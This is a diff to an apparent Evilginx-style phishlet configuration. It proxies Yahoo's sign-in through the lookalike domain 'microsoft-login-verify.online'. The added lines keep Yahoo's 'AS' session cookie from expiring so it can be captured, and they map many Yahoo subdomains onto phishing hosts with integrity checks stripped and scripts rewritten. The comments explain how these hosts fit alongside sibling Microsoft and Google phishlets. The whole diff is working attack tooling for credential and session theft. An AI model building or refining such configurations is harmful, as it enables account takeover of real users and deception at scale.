@@ -27,6 +27,13 @@ base_domain: microsoft-login-verify.online
 # phishlet's rationale): login.yahoo.com just re-drags the sign-in chain.
 live_target: mail.yahoo.com/
 
+# Yahoo scopes its login `AS` session to login.yahoo.com and expires a rival
+# broad `AS` (Domain=.yahoo.com) as a cleaner; collapsing both onto the apex lets
+# the cleaner delete the live cookie (password step -> session-expired). Opt in to
+# preserving the host/apex distinction for this phishlet only; Microsoft is
+# unchanged (its `esctx` cookies keep the old apex mapping).
+host_cookie_scope: true
+
 proxy_hosts:
   - phish_sub: ylogin
     orig_sub: login
@@ -132,6 +139,137 @@ proxy_hosts:
     rewrite_policy:
       strip_integrity: true
       rewrite_js: true
+
+  # --- brand hosts the real sign-in page references --------------------------
+  # The Next.js login page lists these origins for its FrameGuard
+  # (`allowedOrigins`) and aims its no-JS `done=` fallback at www.yahoo.com.
+  # Undeclared, each drifts to `<label>.<apex>`, and phish hosts are ONE shared
+  # namespace across phishlets: `www.<apex>` is Google's, and every other label
+  # falls through to the phishlet with the most hosts (Microsoft), whose apex
+  # catch-all answers `www.microsoft.com` - a dead `help.www.microsoft.com`
+  # (NXDOMAIN). Declaring them pins the label to Yahoo.
+  #
+  # The `y` prefix is deliberate: a bare label would let a Microsoft/Google
+  # drift of the same name land here instead. With the prefix,
+  # `finance.microsoft.com` keeps drifting to `finance.<apex>` (Microsoft) while
+  # `finance.yahoo.com` -> `yfinance.<apex>` (Yahoo). `www` itself is already
+  # taken by Google, so it cannot be reused verbatim.
+  - phish_sub: ywww
+    orig_sub: www
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yfinance
+    orig_sub: finance
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yhelp
+    orig_sub: help
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: ylegal
+    orig_sub: legal
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: ysearch
+    orig_sub: search
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yprofiles
+    orig_sub: profiles
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: ycreators
+    orig_sub: creators
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yshopping
+    orig_sub: shopping
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yhealth
+    orig_sub: health
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: ytech
+    orig_sub: tech
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yautos
+    orig_sub: autos
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: ylocal
+    orig_sub: local
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  - phish_sub: yscout
+    orig_sub: scout
+    domain: yahoo.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
 
 auth_urls:
   - /account/challenge/
